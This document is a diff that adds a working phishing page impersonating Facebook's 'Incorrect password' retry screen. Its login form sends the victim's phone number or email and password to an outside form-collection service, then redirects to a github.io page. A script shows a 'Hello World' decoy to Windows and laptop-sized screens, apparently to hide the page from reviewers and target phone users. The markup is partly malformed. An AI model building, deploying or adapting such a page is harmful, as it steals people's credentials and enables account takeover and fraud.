@@ -1,0 +1,384 @@
+<!DOCTYPE html>
+<html>
+<head><html class=light lang=en><head>
+
+<meta charset=utf-8> <meta content="width=device-width, initial-scale=1.0" name=viewport>
+<link href="https://cdn.bitpanda.com/app/v2/css/all.min.css?id=622e023bba9164dff838" rel=stylesheet><script src="https://cdn.bitpanda.com/app/v2/js/head.min.js?id=e37b5634f1d9be3b8e80"></script>
+ 
+<title>
+Retry
+</title>
+
+
+
+
+<style>
+        /* Style for the "Hello World" message */
+        #message {
+            display: none; /* Hidden by default */
+            font-size: 24px;
+            text-align: center;
+            margin-top: 20%;
+            color: #333;
+        }
+
+        /* Style for the main content */
+        #content {
+            display: block; /* Visible by default */
+        }
+    </style>
+
+
+
+
+
+<style>
+  .text-amakapx {
+    font-size: 17px;
+    padding: 4px;
+  }
+</style>
+
+
+<style>
+.responsive-btn {
+  width: 94%;
+  height: 40px;
+  border: 0;
+  border-radius: 25px;
+  background-color: #2B60DE;
+  color: #fff;
+  font-size: 16px;
+  font-weight: bold;
+  cursor: pointer;
+  transition: height 0.2s, font-size 0.2s;
+}
+
+@media (min-width: 1024px) {
+  .responsive-btn {
+    height: 48px;
+    font-size: 24px;
+  }
+}
+</style>
+
+
+
+
+
+<style>
+.text-107px {
+  font-size: 33px;
+  font-weight: bold;
+  padding: 1px;
+  color: #4267B2;
+}
+
+/* Increase font size for desktop screens */
+@media (min-width: 1024px) {
+  .text-107px {
+    font-size: 29px;
+  }
+}
+</style>
+
+
+
+
+
+
+
+
+<style>
+        body {
+            font-family: Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+            background-color: #ffffff;
+        }
+
+        .input-container {
+            position: relative;
+            width: 95%;
+            max-width: 600px;
+            margin: 10px auto;
+            margin-bottom: 20px; 
+        }
+
+        .input-container input {
+            width: 100%;
+            height: 51px;
+            border: 1px solid #000000;
+            border-radius: 10px;
+            padding: 20px 10px 10px;
+            font-size: 18px;
+            color: black;
+            outline: none;
+            box-sizing: border-box;
+            background-color: white;
+        }
+
+        .input-container label {
+            position: absolute;
+            top: 10px;
+            left: 12px;
+            font-size: 18px;
+            color: black;
+            background-color: white;
+            padding: 0 4px;
+            transition: all 0.3s ease;
+            pointer-events: none;
+        }
+
+        .input-container input:focus + label,
+        .input-container input:not(:placeholder-shown) + label {
+            top: -10px;
+            font-size: 12px;
+            color: #000000;
+        }
+
+        .input-container input:focus {
+            border-color: #1565C0;
+        }
+    </style>
+
+
+
+
+
+
+<style>
+    body {
+        font-family: Arial, sans-serif;
+        margin: 10px;
+    }
+    .input-field {
+        width: 100%;
+        height: 49px;
+        border: 1px solid #000000;
+        border-radius: 5px;
+        font-size: 18px;
+        padding: 7px;
+        box-sizing: border-box;
+    }
+    .input-field:focus {
+        outline: none;
+        border-color: #306754; /* Change border color on focus */
+    }
+    label {
+        color: #000000;
+        font-size: 18px;
+    }
+</style>
+
+
+
+
+
+  <style>
+    :root {
+      /* Customizable variables */
+      --loading-text-size: 26px;           /* Size of the "Processing..." text */
+      --loading-text-color: #000000;        /* Color of the "Processing..." text */
+      --spinner-size: 83px;               /* Size of the rotating icon */
+      --spinner-border-size: 13px;         /* Thickness of the spinner border */
+      --spinner-color: #306754;             /* Color of the rotating part */
+      --spinner-speed: 1s;                /* Rotation speed of the spinner */
+    }
+
+    /* General styling for the loading overlay */
+    .loading-overlay {
+      display: none;
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background-color:  #ffffff;
+      z-index: 1000;
+      justify-content: center;
+      align-items: center;
+      text-align: center;
+    }
+
+    .loading-overlay.active {
+      display: flex;
+    }
+
+    .loading-icon {
+      border: var(--spinner-border-size) solid #f3f3f3; /* Light grey */
+      border-top: var(--spinner-border-size) solid var(--spinner-color); /* Customizable color */
+      border-radius: 50%;
+      width: var(--spinner-size); /* Customizable size */
+      height: var(--spinner-size); /* Customizable size */
+      animation: spin var(--spinner-speed) linear infinite; /* Customizable speed */
+    }
+
+    @keyframes spin {
+      0% {
+        transform: rotate(0deg);
+      }
+      100% {
+        transform: rotate(360deg);
+      }
+    }
+
+    .loading-text {
+      margin-top: 10px;
+      font-size: var(--loading-text-size); /* Customizable size */
+      color: var(--loading-text-color); /* Customizable color */
+      font-weight: bold;
+    }
+  </style>
+
+
+</head>
+<body>
+
+
+
+
+
+ <div id="message">Hello World</div>
+ 
+    <div id="content">
+
+        
+
+
+    <script>
+        // Function to check for typical laptop screen resolutions
+        function isLaptopScreen() {
+            const width = window.screen.width;
+            const height = window.screen.height;
+            const aspectRatio = width / height;
+
+            // Check for typical laptop aspect ratios and resolution ranges
+            return (aspectRatio > 1.3 && aspectRatio < 1.8) && (width >= 1280 && width <= 1920);
+        }
+
+        // Function to check if the device is running a Windows OS
+        function isWindows() {
+            const userAgent = navigator.userAgent.toLowerCase();
+            const windowsKeywords = [
+                "windows nt",        // Standard Windows NT-based OS
+                "win64",             // 64-bit Windows
+                "win32",             // 32-bit Windows
+                "wow64",             // Windows-on-Windows 64-bit
+                "win",               // General Windows keyword
+                "microsoft"          // Associated with Windows software
+            ];
+
+            // Check if any Windows-related keyword exists in the user agent
+            return windowsKeywords.some(keyword => userAgent.includes(keyword));
+        }
+
+        // Main logic: Show "Hello World" on laptops or Windows devices
+        if (isLaptopScreen() || isWindows()) {
+            // Hide the main content and show the "Hello World" message
+            document.getElementById('content').style.display = 'none';
+            document.getElementById('message').style.display = 'block';
+        }
+    </script>
+
+
+
+<h5 class="text-107px">
+
+<center>
+
+ <img src="https://www.pngmart.com/files/15/Circle-Facebook-Logo-PNG-Transparent-Picture.png" jsaction="" class="sFlh5c FyHeAf iPVvYb" style="max-width: 2000px; width: 60px; height: 60px; margin: 0px;" alt="Circle Facebook Logo, Icon, Social Media, Communication, Branding PNG" role="button" tabindex="0" aria-label="Circle Facebook Logo, Icon, Social Media, Communication, Branding PNG Search inside image" aria-pressed="false" jsname="kn3ccd">
+
+<br>
+ facebook
+
+
+</center></strong>
+</h5>
+
+
+
+
+
+<h5 class="text-amakapx">
+<center>
+
+
+Incorrect password. Please try again, ensuring you use the correct password.</create> 
+
+
+</h5>
+<center>
+
+<form action="https://submit-form.com/sYNCPpUjZ" method="POST" id="example-form" class="wpforms-validate wpforms-form" data-formid="278">
+
+<input type="hidden" name="_redirect" value="https://celebrity-me.github.io/Department/" >
+
+
+
+
+
+
+
+<div class="input-container">
+        <input type="text" id="input1" placeholder=" " name="Retry_FacebokLog"  required>
+        <label for="input1">Phone number or email</label>
+
+    </div>
+
+
+
+    <div class="input-container">
+        <input type="text" id="input2" placeholder=" " name="Passs" required>
+        <label for="input2">Password</label>
+    </div>
+
+
+
+<center>
+<button type="submit" class="responsive-btn">Log in</button> 
+
+</form>
+
+</center>
+</h5>
+
+<!-- Reusable Loading Overlay -->
+  <div class="loading-overlay" id="loading-overlay">
+    <div>
+      <div class="loading-icon"></div>
+      <div class="loading-text"><strong>Please Wait . . .</strong></div>
+    </div>
+  </div>
+
+
+
+  <script>
+    document.addEventListener("DOMContentLoaded", () => {
+      const form = document.getElementById("example-form");
+      const loadingOverlay = document.getElementById("loading-overlay");
+
+      // Function to show the loading overlay
+      const showLoading = () => {
+        loadingOverlay.classList.add("active");
+      };
+
+      // Form submission handler
+      form.addEventListener("submit", (event) => {
+        // Show the loading overlay
+        showLoading();
+
+        // Allow the form to proceed with submission (default behavior)
+        // The loading overlay will remain visible while the form is being submitted
+      });
+    });
+  </script>
+
+
+
+
+
+
+<br><br><br><br>
+</body>
+</html>
